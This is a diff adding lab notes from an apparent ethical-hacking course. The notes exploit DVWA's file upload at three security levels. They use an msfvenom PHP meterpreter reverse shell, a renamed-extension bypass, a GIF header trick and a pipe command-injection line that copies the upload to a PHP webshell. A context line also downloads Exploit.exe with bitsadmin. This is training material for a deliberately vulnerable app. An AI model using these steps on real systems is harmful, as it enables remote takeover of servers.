@@ -517,3 +517,47 @@ bitsadmin /transfer Exploit.exe http://10.10.1.13/share/Exploit.exe c:\Exploit.e
 ```
 
 - We can see that `Exploit.exe` is still transferred by BITSAdmin.
+
+# Hacking Web Applications
+
+## Exploit a File Upload Vulnerability at Different Security Levels
+
+```bash
+# Generate payload
+msfvenom -p php/meterpreter/reverse_tcp LHOST=10.10.1.13 LPORT=4444 -f raw
+
+# Save the generated payload (PHP scripts) to "upload.php".
+# Login DMWA on Windows 2022: http://10.10.1.22:8080/dvwa/login.php
+# Downgrade DVWA security to "Low", then, upload the file by "File Upload" web page.
+
+msfconsole
+
+use exploit/multi/handler
+set payload php/meterpreter/reverse_tcp
+set LHOST 10.10.1.13
+set LPORT 4444 
+run
+
+# Visit http://10.10.1.22:8080/dvwa/hackable/uploads/upload.php
+# This will execute the uploaded payload.
+
+# Switch back to Metasploit and view the system details of the victim machine.
+sysinfo
+```
+
+Repeat the steps but:
+- Save the payload as "medium.php.jpg".
+- Downgrade DVWA security level to "medium", then, upload the file by "File Upload" web page.
+- Intercept the request and rename "medium.php.jpg" as "medium.php".
+- Visit http://10.10.1.22:8080/dvwa/hackable/uploads/medium.php
+
+Repeat the steps but:
+- Add "GIF98" to the first line in payload and save the payload as "high.jpeg".
+- Downgrade DVWA security level to "high", then, upload the file by "File Upload" web page.
+- Visit DVWA "Command Injection" web page, then, input the following like in "Enter an IP address" input box:
+
+```
+|copy C:\wamp64\www\DVWA\hackable\uploads\high.jpeg C:\wamp64\www\DVWA\hackable\uploads\shell.php`
+```
+
+- Visit http://10.10.1.22:8080/dvwa/hackable/uploads/shell.php
